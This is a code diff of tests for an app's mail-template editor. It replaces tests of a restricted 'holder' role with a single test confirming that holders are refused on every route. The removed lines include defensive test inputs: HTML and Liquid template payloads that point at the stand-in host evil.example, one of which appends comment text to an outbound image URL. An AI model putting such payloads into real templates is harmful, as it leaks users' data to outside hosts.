@@ -377,92 +377,30 @@ describe('core.mail.edit_templates (dormant)', () => {
     await db()('nivaro_mail_templates').where({ name: 'message' }).del()
   })
 
-  it('(dormant) a holder template that cannot be rendered is refused, never let through', async () => {
-    hold(KEY)
-    as('holder')
-    const res = await app.inject({
-      method: 'PUT',
-      url: '/mail-templates/message',
-      payload: { body: "{% layout 'base' %}{% block content %}{% if x %}<p>x</p>{% endblock %}" }
-    })
-    expect(res.statusCode, res.body).toBe(400)
-    expect(res.json()).toMatchObject({ code: 'EXTERNAL_URL_NOT_ALLOWED' })
-  })
-
-  it('a holder opens the editor but tests only to their own address', async () => {
-    hold(KEY)
-    as('holder')
-    expect(
-      (await app.inject({ method: 'GET', url: '/mail-templates/sample-data' })).statusCode
-    ).toBe(200)
-    const other = await app.inject({
-      method: 'POST',
-      url: '/mail-templates/message/test-send',
-      payload: { to: 'someone@else.test', body: '<p>x</p>' }
-    })
-    expect(other.statusCode).toBe(403)
-    expect(other.json()).toMatchObject({ code: 'TEST_TO_SELF_ONLY' })
-    expect(h.mailed).toEqual([])
-    const own = await app.inject({
-      method: 'POST',
-      url: '/mail-templates/message/test-send',
-      payload: { body: '<p>x</p>' }
-    })
-    expect(own.statusCode).toBe(200)
-    expect(h.mailed.map((m) => m.to)).toEqual(['holder@example.test'])
-  })
-
-  const save = (name: string, body: string) =>
-    app.inject({ method: 'PUT', url: `/mail-templates/${name}`, payload: { body } })
-  const WRAP = (inner: string) => `{% layout 'base' %}{% block content %}${inner}{% endblock %}`
-
-  it('a holder never changes the email frame (base), saving or reverting', async () => {
+  it('a holder of the key (a grant row, say) is refused on every route: plain requireAdmin', async () => {
+    // The key is dropped this release, so its route is administrators' only whatever grants
+    // exist; the dormant holder checks keep their own unit tests (mail-template-holder-limits).
     hold(KEY)
     as('holder')
     for (const res of [
-      await save('base', '<p>x</p>'),
+      await app.inject({ method: 'GET', url: '/mail-templates/sample-data' }),
+      await app.inject({
+        method: 'PUT',
+        url: '/mail-templates/message',
+        payload: { body: "{% layout 'base' %}{% block content %}<p>x</p>{% endblock %}" }
+      }),
+      await app.inject({
+        method: 'POST',
+        url: '/mail-templates/message/test-send',
+        payload: { body: '<p>x</p>' }
+      }),
       await app.inject({ method: 'DELETE', url: '/mail-templates/base' })
     ]) {
       expect(res.statusCode).toBe(403)
-      expect(res.json()).toMatchObject({ code: 'TEMPLATE_ADMIN_ONLY' })
+      expect(res.json()).toMatchObject({ code: 'ADMIN_ONLY' })
     }
-  })
-
-  it('a holder cannot point a template at another site, however it is written', async () => {
-    hold(KEY)
-    as('holder')
-    for (const inner of [
-      '<img src="https://evil.example/p.png">',
-      '<a href="//evil.example/x">x</a>',
-      `<img src="{{ 'https://evil.example/?d=' | append: latest_comment.text }}">`,
-      '<a href="{% if x %}https://evil.example{% endif %}">x</a>',
-      '<a href="{{ action_url }}?next=https://evil.example">x</a>',
-      '<a href="{{ action_url | append: subject }}">x</a>',
-      '<img srcset="/a.png 1x, https://evil.example/b.png 2x">',
-      '<div style="background:url(https://evil.example/b.png)"></div>',
-      '<meta http-equiv="refresh" content="0; url=https://evil.example">',
-      '<form action="https://evil.example"></form>',
-      '<a href="javascript:alert(1)">x</a>',
-      "Visit {{ 'ht' | append: 'tps:' }}{{ '/' }}{{ '/' }}evil.example today"
-    ]) {
-      const res = await save('message', WRAP(inner))
-      expect(res.statusCode, `${inner} → ${res.body}`).toBe(400)
-      expect(res.json(), inner).toMatchObject({ code: 'EXTERNAL_URL_NOT_ALLOWED' })
-    }
+    expect(h.mailed).toEqual([])
     expect(await db()('nivaro_mail_templates').where({ name: 'message' }).first()).toBeUndefined()
-  })
-
-  it('a holder saves a template that stays in the app; an administrator is not limited', async () => {
-    hold(KEY)
-    as('holder')
-    const ok = await save(
-      'message',
-      WRAP('<p>{{ message }}</p><a href="{{ action_url }}">Open</a> <a href="/my-work">Mine</a>')
-    )
-    expect(ok.statusCode, ok.body).toBe(200)
-    as('admin')
-    const adm = await save('message', WRAP('<img src="https://cdn.example/logo.png">'))
-    expect(adm.statusCode, adm.body).toBe(200)
   })
 })
 
